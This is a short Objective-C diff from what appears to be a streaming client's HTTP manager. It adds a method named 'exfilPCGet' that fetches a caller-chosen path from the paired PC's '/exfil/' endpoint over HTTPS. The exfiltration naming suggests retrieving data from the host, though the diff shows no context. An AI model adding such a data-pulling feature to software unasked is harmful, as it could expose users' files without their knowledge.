@@ -215,6 +215,26 @@
     return status;
 }
 
+- (NSData*) exfilPCGet:(NSString*)path status:(NSInteger*)status {
+    *status = NSURLErrorBadURL;
+    NSURL* url = [NSURL URLWithString:[NSString stringWithFormat:@"https://%@:47920/exfil/%@", _urlSafeHostName, path]];
+    if (url == nil || _serverCert == nil) return nil;
+    __block NSInteger answer = NSURLErrorUnknown;
+    __block NSData* body = nil;
+    dispatch_semaphore_t done = dispatch_semaphore_create(0);
+    NSURLSession* urlSession = [NSURLSession sessionWithConfiguration:[NSURLSessionConfiguration ephemeralSessionConfiguration] delegate:self delegateQueue:nil];
+    [[urlSession dataTaskWithRequest:[NSURLRequest requestWithURL:url cachePolicy:NSURLRequestReloadIgnoringLocalCacheData timeoutInterval:NORMAL_TIMEOUT_SEC]
+                   completionHandler:^(NSData* data, NSURLResponse* response, NSError* error) {
+        answer = error != nil ? (error.code < 0 ? error.code : -1) : [(NSHTTPURLResponse*)response statusCode];
+        if (error == nil) body = data;
+        dispatch_semaphore_signal(done);
+    }] resume];
+    dispatch_semaphore_wait(done, DISPATCH_TIME_FOREVER);
+    [urlSession invalidateAndCancel];
+    *status = answer;
+    return answer == 200 ? body : nil;
+}
+
 - (NSURLRequest*) createRequestFromString:(NSString*) urlString timeout:(int)timeout {
     NSURL* url = [[NSURL alloc] initWithString:urlString];
     NSMutableURLRequest* request = [NSMutableURLRequest requestWithURL:url];
